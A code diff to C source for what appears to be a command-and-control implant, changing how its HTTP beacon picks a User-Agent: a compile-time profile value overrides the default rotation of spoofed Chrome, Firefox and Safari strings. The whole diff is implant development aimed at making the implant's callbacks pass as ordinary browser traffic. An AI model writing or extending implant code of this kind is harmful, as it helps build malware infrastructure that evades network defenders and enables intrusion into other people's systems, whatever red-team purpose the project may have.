@@ -50,6 +50,7 @@ static HINTERNET g_hConnect  = NULL;
 static IMPLANT_CONFIG g_Config = { 0 };
 static BOOL g_bUseHTTPS = FALSE;
 
+#ifndef PROFILE_USER_AGENT
 static const CHAR* g_UserAgents[] = {
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0",
@@ -57,6 +58,7 @@ static const CHAR* g_UserAgents[] = {
     "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
 };
 #define NUM_USER_AGENTS (sizeof(g_UserAgents) / sizeof(g_UserAgents[0]))
+#endif
 
 // =============================================
 // Base64 encode (Windows CryptBinaryToStringA)
@@ -459,9 +461,13 @@ static BOOL HttpPost(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRespon
     WCHAR wszPath[256] = { 0 };
     MultiByteToWideChar(CP_UTF8, 0, szPath, -1, wszPath, 256);
 
-    // Pick random User-Agent
+    // Pick User-Agent (profile override if generated, else rotate defaults)
     WCHAR wszUA[512] = { 0 };
+#ifdef PROFILE_USER_AGENT
+    MultiByteToWideChar(CP_UTF8, 0, PROFILE_USER_AGENT, -1, wszUA, 512);
+#else
     MultiByteToWideChar(CP_UTF8, 0, g_UserAgents[GetTickCount() % NUM_USER_AGENTS], -1, wszUA, 512);
+#endif
 
     // Use HTTPS flag only if server URL starts with https://
     DWORD dwReqFlags = g_bUseHTTPS ? WINHTTP_FLAG_SECURE : 0;
